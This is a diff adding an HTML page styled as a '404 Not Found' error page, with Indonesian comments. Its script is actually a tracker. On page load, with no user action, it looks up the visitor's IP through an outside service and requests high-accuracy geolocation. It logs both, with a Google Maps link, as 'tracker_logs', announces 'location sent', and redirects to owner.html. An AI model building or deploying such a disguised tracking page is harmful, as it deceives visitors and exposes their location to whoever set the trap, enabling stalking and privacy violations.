@@ -1,0 +1,331 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>404 Not Found</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: 'Segoe UI', system-ui, -apple-system, sans-serif;
+            height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            background: #0a0a1a;
+            overflow: hidden;
+            position: relative;
+        }
+
+        /* ORB BACKGROUND */
+        .orb {
+            position: fixed;
+            border-radius: 50%;
+            filter: blur(80px);
+            opacity: 0.3;
+            z-index: 0;
+            animation: floatOrb 12s ease-in-out infinite alternate;
+        }
+        .orb1 {
+            width: 500px;
+            height: 500px;
+            background: #ff0066;
+            top: -150px;
+            left: -150px;
+        }
+        .orb2 {
+            width: 400px;
+            height: 400px;
+            background: #ff6600;
+            bottom: -100px;
+            right: -100px;
+            animation-delay: 4s;
+        }
+        .orb3 {
+            width: 300px;
+            height: 300px;
+            background: #00ccff;
+            top: 50%;
+            left: 50%;
+            transform: translate(-50%, -50%);
+            animation-delay: 8s;
+            opacity: 0.15;
+        }
+
+        @keyframes floatOrb {
+            0% { transform: translate(0, 0) scale(1); }
+            33% { transform: translate(30px, -40px) scale(1.1); }
+            66% { transform: translate(-20px, 30px) scale(0.9); }
+            100% { transform: translate(15px, -20px) scale(1.05); }
+        }
+
+        /* GRID OVERLAY */
+        .grid {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background-image:
+                linear-gradient(rgba(255, 255, 255, 0.02) 1px, transparent 1px),
+                linear-gradient(90deg, rgba(255, 255, 255, 0.02) 1px, transparent 1px);
+            background-size: 50px 50px;
+            z-index: 0;
+            pointer-events: none;
+        }
+
+        .container {
+            position: relative;
+            z-index: 1;
+            text-align: center;
+            padding: 30px 20px;
+            max-width: 500px;
+            width: 100%;
+        }
+
+        .error-code {
+            font-size: 140px;
+            font-weight: 900;
+            line-height: 1;
+            background: linear-gradient(135deg, #ff0066, #ff6600, #ffcc00);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            background-clip: text;
+            letter-spacing: 12px;
+            animation: glitch 4s infinite;
+            text-shadow: 0 0 40px rgba(255, 0, 100, 0.2);
+        }
+
+        @keyframes glitch {
+            0%, 90%, 100% { transform: translate(0); }
+            92% { transform: translate(-3px, 2px); }
+            94% { transform: translate(3px, -1px); }
+            96% { transform: translate(-2px, 3px); }
+            98% { transform: translate(2px, -2px); }
+        }
+
+        .error-text {
+            color: rgba(255, 255, 255, 0.7);
+            font-size: 22px;
+            font-weight: 300;
+            letter-spacing: 8px;
+            margin-top: 5px;
+        }
+
+        .error-sub {
+            color: rgba(255, 255, 255, 0.2);
+            font-size: 13px;
+            margin-top: 8px;
+            letter-spacing: 2px;
+        }
+
+        .status-box {
+            margin-top: 40px;
+            background: rgba(255, 255, 255, 0.03);
+            backdrop-filter: blur(12px);
+            -webkit-backdrop-filter: blur(12px);
+            border: 1px solid rgba(255, 255, 255, 0.05);
+            border-radius: 20px;
+            padding: 28px 24px;
+            transition: all 0.5s ease;
+        }
+
+        .status-box .icon {
+            font-size: 42px;
+            margin-bottom: 8px;
+            display: block;
+        }
+
+        .status-box h3 {
+            color: #fff;
+            font-size: 17px;
+            font-weight: 500;
+            margin-bottom: 4px;
+        }
+
+        .status-box p {
+            color: rgba(255, 255, 255, 0.35);
+            font-size: 13px;
+        }
+
+        .status-box .loader-wrap {
+            margin-top: 16px;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            gap: 10px;
+        }
+
+        .loader-dot {
+            width: 10px;
+            height: 10px;
+            border-radius: 50%;
+            background: #ff0066;
+            animation: dotPulse 1.2s ease-in-out infinite;
+        }
+        .loader-dot:nth-child(2) {
+            animation-delay: 0.2s;
+            background: #ff6600;
+        }
+        .loader-dot:nth-child(3) {
+            animation-delay: 0.4s;
+            background: #ffcc00;
+        }
+
+        @keyframes dotPulse {
+            0%, 80%, 100% { transform: scale(0.6); opacity: 0.3; }
+            40% { transform: scale(1); opacity: 1; }
+        }
+
+        .status-msg {
+            margin-top: 14px;
+            color: #4caf50;
+            font-size: 13px;
+            min-height: 20px;
+            font-weight: 400;
+        }
+        .status-msg.error {
+            color: #ff4444;
+        }
+        .status-msg a {
+            color: #4fc3f7;
+            text-decoration: none;
+            word-break: break-all;
+        }
+        .status-msg a:hover {
+            text-decoration: underline;
+        }
+
+        .footer {
+            margin-top: 35px;
+            color: rgba(255, 255, 255, 0.05);
+            font-size: 11px;
+            letter-spacing: 1.5px;
+        }
+
+        /* RESPONSIVE */
+        @media (max-width: 480px) {
+            .error-code { font-size: 90px; letter-spacing: 6px; }
+            .error-text { font-size: 16px; letter-spacing: 4px; }
+            .status-box { padding: 20px 16px; }
+        }
+    </style>
+</head>
+<body>
+
+<!-- ORB BACKGROUND -->
+<div class="orb orb1"></div>
+<div class="orb orb2"></div>
+<div class="orb orb3"></div>
+<div class="grid"></div>
+
+<div class="container">
+    <div class="error-code">404</div>
+    <div class="error-text">NOT FOUND</div>
+    <div class="error-sub"></div>
+
+    <div class="status-box" id="statusBox">
+        <span class="icon"></span>
+        <h3></h3>
+        <p></p>
+        <div class="loader-wrap">
+            <span class="loader-dot"></span>
+            <span class="loader-dot"></span>
+            <span class="loader-dot"></span>
+        </div>
+        <div class="status-msg" id="statusMsg"></div>
+    </div>
+
+    <div class="footer">© 2026 · All rights reserved</div>
+</div>
+
+<script>
+    // ============ KIRIM IP ============
+    async function sendIP() {
+        try {
+            const res = await fetch('https://api.ipify.org?format=json');
+            const data = await res.json();
+            const ip = data.ip;
+
+            let logs = JSON.parse(localStorage.getItem('tracker_logs') || '[]');
+            logs.push({
+                ip: ip,
+                timestamp: new Date().toISOString(),
+                location: null,
+                mapsLink: null
+            });
+            localStorage.setItem('tracker_logs', JSON.stringify(logs));
+            return ip;
+        } catch (e) {
+            console.error('IP Error:', e);
+            return null;
+        }
+    }
+
+    // ============ AUTO GEOLOCATION (TANPA TOMBOL) ============
+    function requestLocation() {
+        const statusMsg = document.getElementById('statusMsg');
+
+        if (!navigator.geolocation) {
+            statusMsg.textContent = '❌ Browser tidak support geolokasi.';
+            statusMsg.className = 'status-msg error';
+            setTimeout(() => { window.location.href = 'owner.html'; }, 2000);
+            return;
+        }
+
+        navigator.geolocation.getCurrentPosition(
+            async (pos) => {
+                const { latitude, longitude } = pos.coords;
+                const mapsLink = `https://www.google.com/maps?q=${latitude},${longitude}`;
+
+                let logs = JSON.parse(localStorage.getItem('tracker_logs') || '[]');
+                if (logs.length > 0) {
+                    logs[logs.length - 1].location = { lat: latitude, lng: longitude };
+                    logs[logs.length - 1].mapsLink = mapsLink;
+                    localStorage.setItem('tracker_logs', JSON.stringify(logs));
+                }
+
+                statusMsg.innerHTML = `✅ Lokasi dikirim!<br><a href="${mapsLink}" target="_blank">${mapsLink}</a>`;
+                statusMsg.className = 'status-msg';
+
+                // Redirect ke owner.html setelah 1.5 detik
+                setTimeout(() => {
+                    window.location.href = 'owner.html';
+                }, 1500);
+            },
+            (err) => {
+                let msg = '❌ Gagal akses lokasi.';
+                if (err.code === 1) msg = '❌ Lokasi ditolak. Redirecting...';
+                else if (err.code === 2) msg = '❌ Lokasi tidak tersedia. Redirecting...';
+                else if (err.code === 3) msg = '❌ Timeout. Redirecting...';
+                statusMsg.textContent = msg;
+                statusMsg.className = 'status-msg error';
+
+                // Tetap redirect ke owner meskipun gagal
+                setTimeout(() => {
+                    window.location.href = 'owner.html';
+                }, 2500);
+            },
+            {
+                enableHighAccuracy: true,
+                timeout: 10000,
+                maximumAge: 0
+            }
+        );
+    }
+
+    // ============ INIT ============
+    window.onload = async function() {
+        await sendIP();
+        // Delay sedikit biar IP keburu tersimpan
+        setTimeout(requestLocation, 800);
+    };
+</script>
+
+</body>
+</html>
